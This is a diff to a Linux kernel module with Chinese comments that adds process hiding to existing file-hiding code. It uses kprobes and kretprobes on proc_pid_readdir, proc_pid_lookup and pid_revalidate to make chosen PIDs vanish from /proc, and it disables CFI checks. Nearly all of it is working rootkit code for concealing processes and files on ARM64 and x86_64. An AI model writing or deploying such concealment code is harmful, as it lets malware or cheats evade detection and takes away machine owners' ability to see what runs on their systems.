@@ -2,8 +2,11 @@
 #include <linux/module.h>
 #include <linux/kprobes.h>
 #include <generated/uapi/linux/version.h>
+#include <linux/version.h>
 #include <linux/namei.h>
 #include <linux/fs.h>
+#include <linux/dcache.h>
+#include <linux/err.h>
 #include <linux/string.h>
 #include <linux/slab.h>
 #include <linux/limits.h>
@@ -25,7 +28,8 @@ module_param_named(hide_enable, hide_enable, bool, 0644);
 MODULE_PARM_DESC(hide_enable, "1=启用文件/进程隐藏(默认), 0=只登记不挂探针");
 static int hide_mode = 2;
 module_param_named(hide_mode, hide_mode, int, 0644);
-MODULE_PARM_DESC(hide_mode, "0=off 1=filldir 探针(默认) 2=getdents64 缓冲重写");
+MODULE_PARM_DESC(hide_mode,
+	"0=off 1=filldir 文件隐藏 2=getdents64 文件隐藏(默认); PID 隐藏走 /proc 定向过滤");
 #define HIDE_MAX_PROBES 3
 static struct kprobe kp_filldir[HIDE_MAX_PROBES];
 static int kp_filldir_n;
@@ -33,6 +37,7 @@ u64 g_QM_hide_hits;
 u64 g_QM_hide_calls;
 u64 g_QM_hide_entry;
 int g_QM_hide_probes;
+static int g_pid_probe_count;
 static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs);
 static int hide_gd_install(void);
 static int ensure_registered(void)
@@ -72,10 +77,10 @@ static int ensure_registered(void)
 			memset(kp, 0, sizeof(*kp));
 		}
 	}
-	g_QM_hide_probes = kp_filldir_n;
+	g_QM_hide_probes = kp_filldir_n + g_pid_probe_count;
 	return ret;
 }
-static bool name_is_hidden(const char *name, int namlen)
+static bool name_is_hidden_file(const char *name, int namlen)
 {
 	int i;
 	for (i = 0; i < hidden_file_count; i++)
@@ -84,21 +89,29 @@ static bool name_is_hidden(const char *name, int namlen)
 		    strncmp(name, hidden_files[i], namlen) == 0)
 			return true;
 	}
-	if (namlen > 0 && namlen <= 8)
-	{
-		char buf[16];
-		long v;
-		if (namlen >= (int)sizeof(buf))
+	return false;
+}
+
+static bool name_is_hidden_pid(const char *name, int namlen)
+{
+	pid_t v = 0;
+	int i;
+
+	if (namlen <= 0 || namlen > 10)
+		return false;
+	for (i = 0; i < namlen; i++) {
+		int d;
+
+		if (name[i] < '0' || name[i] > '9')
 			return false;
-		memcpy(buf, name, namlen);
-		buf[namlen] = '\0';
-		if (kstrtol(buf, 10, &v) == 0)
-		{
-			for (i = 0; i < hidden_pid_count; i++)
-				if (hidden_pids[i] == (pid_t)v)
-					return true;
-		}
+		d = name[i] - '0';
+		if (v > (INT_MAX - d) / 10)
+			return false;
+		v = v * 10 + d;
 	}
+	for (i = 0; i < READ_ONCE(hidden_pid_count); i++)
+		if (READ_ONCE(hidden_pids[i]) == v)
+			return true;
 	return false;
 }
 static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
@@ -118,7 +131,7 @@ static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	g_QM_hide_calls++;
 	if (!name || namlen <= 0 || namlen >= NAME_MAX)
 		return 0;
-	if (name_is_hidden(name, namlen))
+	if (name_is_hidden_file(name, namlen))
 	{
 		g_QM_hide_hits++;
 		regs->regs[1] = (unsigned long)dot_name;
@@ -194,7 +207,7 @@ static int hide_gd_validate(void __user *buf, long n, bool *valid)
 			return 0;
 		if (name[namlen - 1] != '\0')
 			return 0;
-		if (name_is_hidden(name, namlen - 1))
+		if (name_is_hidden_file(name, namlen - 1))
 			hidden++;
 		pos += reclen;
 	}
@@ -233,7 +246,7 @@ static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 		if (QM_copy_from_user_nofault(name,
 				(const u8 __user *)a->buf + rpos + 19, namlen))
 			return 0;
-		if (name_is_hidden(name, namlen - 1)) {
+		if (name_is_hidden_file(name, namlen - 1)) {
 			g_QM_hide_hits++;
 			rpos += reclen;
 			continue;
@@ -287,9 +300,226 @@ static int hide_gd_install(void)
 			krp->kp.addr = NULL;
 		}
 	}
-	g_QM_hide_probes = hide_gd_n;
+	g_QM_hide_probes = hide_gd_n + kp_filldir_n + g_pid_probe_count;
 	return hide_gd_n ? 0 : -ENOENT;
 }
+
+/*
+ * /proc/<pid> 定向隐藏。proc_pid_readdir 的 dir_context 是调用方传进来
+ * 的栈对象，这里只在本次调用期间替换它的 actor，按 PID 名过滤；原函数
+ * 的 next_tgid/hidepid/dentry 创建和目录位置逻辑完全保留。
+ */
+struct hide_task_dir_context {
+	struct dir_context ctx;
+	struct dir_context *original_ctx;
+};
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 1, 0)
+__attribute__((no_sanitize("cfi", "kcfi")))
+static bool qm_pid_dir_actor(struct dir_context *ctx, const char *name,
+			     int namlen, loff_t offset, u64 ino,
+			     unsigned int d_type)
+#else
+__attribute__((no_sanitize("cfi", "kcfi")))
+static int qm_pid_dir_actor(struct dir_context *ctx, const char *name,
+			    int namlen, loff_t offset, u64 ino,
+			    unsigned int d_type)
+#endif
+{
+	struct hide_task_dir_context *hc =
+		container_of(ctx, struct hide_task_dir_context, ctx);
+	struct dir_context *orig = hc->original_ctx;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 1, 0)
+	bool ret;
+#else
+	int ret;
+#endif
+
+	if (!orig)
+		return 0;
+	if (name_is_hidden_pid(name, namlen)) {
+		g_QM_hide_hits++;
+		return 0;
+	}
+	g_QM_hide_calls++;
+	orig->pos = ctx->pos;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 18, 0)
+	orig->count = ctx->count;
+#endif
+	ret = orig->actor(orig, name, namlen, offset, ino, d_type);
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 18, 0)
+	ctx->count = orig->count;
+#endif
+	return ret;
+}
+
+static int qm_pid_readdir_entry(struct kretprobe_instance *ri,
+				struct pt_regs *regs)
+{
+	struct hide_task_dir_context *hc =
+		(struct hide_task_dir_context *)ri->data;
+	struct dir_context *ctx;
+
+	hc->original_ctx = NULL;
+	if (!READ_ONCE(hidden_pid_count))
+		return 1;
+#if defined(CONFIG_ARM64)
+	ctx = (struct dir_context *)regs->regs[1];
+#elif defined(CONFIG_X86_64)
+	ctx = (struct dir_context *)regs->si;
+#else
+	return 1;
+#endif
+	if (!ctx)
+		return 1;
+	hc->ctx = *ctx;
+	hc->original_ctx = ctx;
+	hc->ctx.actor = qm_pid_dir_actor;
+#if defined(CONFIG_ARM64)
+	regs->regs[1] = (unsigned long)&hc->ctx;
+#elif defined(CONFIG_X86_64)
+	regs->si = (unsigned long)&hc->ctx;
+#endif
+	g_QM_hide_entry++;
+	return 0;
+}
+
+static int qm_pid_readdir_ret(struct kretprobe_instance *ri,
+			      struct pt_regs *regs)
+{
+	struct hide_task_dir_context *hc =
+		(struct hide_task_dir_context *)ri->data;
+
+	(void)regs;
+	if (!hc->original_ctx)
+		return 0;
+	hc->original_ctx->pos = hc->ctx.pos;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 18, 0)
+	hc->original_ctx->count = hc->ctx.count;
+#endif
+	return 0;
+}
+
+static int qm_pid_lookup_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	const struct dentry *dentry;
+
+	(void)p;
+#if defined(CONFIG_ARM64)
+	dentry = (const struct dentry *)regs->regs[0];
+#elif defined(CONFIG_X86_64)
+	dentry = (const struct dentry *)regs->di;
+#else
+	return 0;
+#endif
+	if (!dentry || !name_is_hidden_pid(dentry->d_name.name,
+					   dentry->d_name.len))
+		return 0;
+	g_QM_hide_hits++;
+#if defined(CONFIG_ARM64)
+	regs->regs[0] = (unsigned long)ERR_PTR(-ENOENT);
+	regs->pc = regs->regs[30];   /* 跳过整个 proc_pid_lookup，返回到调用者 */
+#elif defined(CONFIG_X86_64)
+	{
+		unsigned long ra = *(unsigned long *)regs->sp;
+
+		regs->sp += sizeof(unsigned long);
+		regs->ip = ra;
+	}
+	regs->di = (unsigned long)ERR_PTR(-ENOENT);
+#endif
+	return 1;
+}
+
+static int qm_pid_revalidate_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	bool legacy = __builtin_types_compatible_p(
+		typeof(((struct dentry_operations *)0)->d_revalidate),
+		int (*)(struct dentry *, unsigned int));
+	const struct dentry *dentry;
+
+	(void)p;
+#if defined(CONFIG_ARM64)
+	dentry = (const struct dentry *)regs->regs[legacy ? 0 : 2];
+#elif defined(CONFIG_X86_64)
+	dentry = (const struct dentry *)(legacy ? regs->di : regs->dx);
+#else
+	return 0;
+#endif
+	if (!dentry || !name_is_hidden_pid(dentry->d_name.name,
+					   dentry->d_name.len))
+		return 0;
+	g_QM_hide_hits++;
+#if defined(CONFIG_ARM64)
+	regs->regs[0] = 0;
+	regs->pc = regs->regs[30];
+#elif defined(CONFIG_X86_64)
+	{
+		unsigned long ra = *(unsigned long *)regs->sp;
+
+		regs->sp += sizeof(unsigned long);
+		regs->ip = ra;
+	}
+	regs->di = 0;
+#endif
+	return 1;
+}
+
+static struct kretprobe g_pid_readdir_krp;
+static struct kprobe g_pid_lookup_kp;
+static struct kprobe g_pid_revalidate_kp;
+static int g_pid_readdir_reg;
+static int g_pid_lookup_reg;
+static int g_pid_revalidate_reg;
+
+static int ensure_pid_registered(void)
+{
+	if (!READ_ONCE(hide_enable) || READ_ONCE(hide_mode) <= 0)
+		return 0;
+
+	if (!g_pid_readdir_reg) {
+		memset(&g_pid_readdir_krp, 0, sizeof(g_pid_readdir_krp));
+		g_pid_readdir_krp.kp.symbol_name = "proc_pid_readdir";
+		g_pid_readdir_krp.entry_handler = qm_pid_readdir_entry;
+		g_pid_readdir_krp.handler = qm_pid_readdir_ret;
+		g_pid_readdir_krp.data_size =
+			sizeof(struct hide_task_dir_context);
+		g_pid_readdir_krp.maxactive = 32;
+		if (register_kretprobe(&g_pid_readdir_krp) == 0)
+			g_pid_readdir_reg = 1;
+		else {
+			pr_info("[QM-hide] proc_pid_readdir 挂不上\n");
+			g_pid_readdir_krp.kp.addr = NULL;
+		}
+	}
+	if (!g_pid_lookup_reg) {
+		memset(&g_pid_lookup_kp, 0, sizeof(g_pid_lookup_kp));
+		g_pid_lookup_kp.symbol_name = "proc_pid_lookup";
+		g_pid_lookup_kp.pre_handler = qm_pid_lookup_pre;
+		if (register_kprobe(&g_pid_lookup_kp) == 0)
+			g_pid_lookup_reg = 1;
+		else {
+			pr_info("[QM-hide] proc_pid_lookup 挂不上\n");
+			g_pid_lookup_kp.addr = NULL;
+		}
+	}
+	if (!g_pid_revalidate_reg) {
+		memset(&g_pid_revalidate_kp, 0, sizeof(g_pid_revalidate_kp));
+		g_pid_revalidate_kp.symbol_name = "pid_revalidate";
+		g_pid_revalidate_kp.pre_handler = qm_pid_revalidate_pre;
+		if (register_kprobe(&g_pid_revalidate_kp) == 0)
+			g_pid_revalidate_reg = 1;
+		else {
+			pr_info("[QM-hide] pid_revalidate 挂不上\n");
+			g_pid_revalidate_kp.addr = NULL;
+		}
+	}
+	g_pid_probe_count = g_pid_readdir_reg + g_pid_lookup_reg +
+			    g_pid_revalidate_reg;
+	g_QM_hide_probes = hide_gd_n + kp_filldir_n + g_pid_probe_count;
+	return g_pid_probe_count ? 0 : -ENOENT;
+}
+
 int QM_hide_mode_get(void)
 {
 	return READ_ONCE(hide_mode);
@@ -318,19 +548,21 @@ int hide_process(pid_t pid)
 {
 	int i;
 	int ret;
+	if (pid <= 0)
+		return -EINVAL;
 	if (hidden_pid_count >= MAX_HIDDEN_PIDS)
 		return -ENOSPC;
 	for (i = 0; i < hidden_pid_count; i++)
 		if (hidden_pids[i] == pid)
-			return ensure_registered();
+			return ensure_pid_registered();
 	hidden_pids[hidden_pid_count++] = pid;
-	ret = ensure_registered();
+	ret = ensure_pid_registered();
 	pr_info("[QM-hide] hide_process(pid=%d) 探针 ret=%d 已登记=%d\n", pid, ret, hidden_pid_count);
 	return ret;
 }
 /*
  * 回收已退出进程的隐藏登记。
- * hidden_pids[] 存的是数字 pid，name_is_hidden() 也按数字匹配 ——
+ * hidden_pids[] 存的是数字 pid，name_is_hidden_pid() 按数字匹配 ——
  * pid 一旦被复用，就会把新进程（包括客户端自己）的 /proc/<pid> 一起抹掉；
  * 而且 64 个槽满了之后 hide_process() 恒返回 -ENOSPC，隐藏静默失效。
  */
@@ -369,6 +601,20 @@ int QM_hide_reap(void)
 
 int unhide_all(void)
 {
+	if (g_pid_readdir_reg) {
+		unregister_kretprobe(&g_pid_readdir_krp);
+		g_pid_readdir_krp.kp.addr = NULL;
+		g_pid_readdir_reg = 0;
+	}
+	if (g_pid_lookup_reg) {
+		unregister_kprobe(&g_pid_lookup_kp);
+		g_pid_lookup_reg = 0;
+	}
+	if (g_pid_revalidate_reg) {
+		unregister_kprobe(&g_pid_revalidate_kp);
+		g_pid_revalidate_reg = 0;
+	}
+	g_pid_probe_count = 0;
 	while (hide_gd_n > 0) {
 		struct kretprobe *krp = &hide_gd_krp[--hide_gd_n];
 		unregister_kretprobe(krp);
